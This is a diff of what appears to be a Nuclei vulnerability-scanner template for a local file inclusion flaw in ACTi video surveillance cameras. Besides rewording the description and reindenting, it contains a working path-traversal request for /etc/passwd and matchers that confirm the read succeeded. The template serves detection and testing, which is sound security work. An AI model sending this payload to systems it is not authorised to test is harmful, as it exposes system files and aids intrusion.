@@ -4,10 +4,10 @@ info:
   name: ACTi-Video Monitoring - Local File Inclusion
   author: DhiyaneshDk
   severity: high
-  description: |
-    ACTI video surveillance has loopholes in reading any files
+  description: |-
+    The ACTi video surveillance system has a vulnerability allowing unauthorized access to internal files. This could expose sensitive system information, increasing the risk of further security issues. The IT team should investigate and apply necessary security updates.
   reference:
-    - https://www.cnblogs.com/hmesed/p/16292252.html
+  - https://www.cnblogs.com/hmesed/p/16292252.html
   classification:
     cpe: cpe:2.3:o:acti:camera_firmware:*:*:*:*:*:*:*:*
   metadata:
@@ -20,23 +20,23 @@ info:
   tags: acti,lfi,iot,video,monitoring,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/images/../../../../../../../../etc/passwd"
+- method: GET
+  path:
+  - "{{BaseURL}}/images/../../../../../../../../etc/passwd"
 
-    matchers-condition: and
-    matchers:
-      - type: regex
-        part: body
-        regex:
-          - "root:.*:0:0:"
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    regex:
+    - "root:.*:0:0:"
 
-      - type: word
-        part: header
-        words:
-          - "application/octet-stream"
+  - type: word
+    part: header
+    words:
+    - "application/octet-stream"
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a0047304502207cbe35b5818f89ec37b3548dfcea24237b3efa5a9e549ac4d2f003996861c8a7022100a216008607f3e5205ec96736c8196d4cca7bc87e85eaf7f146f08ddd60050093:922c64590222798bb761d5b6d8e72950
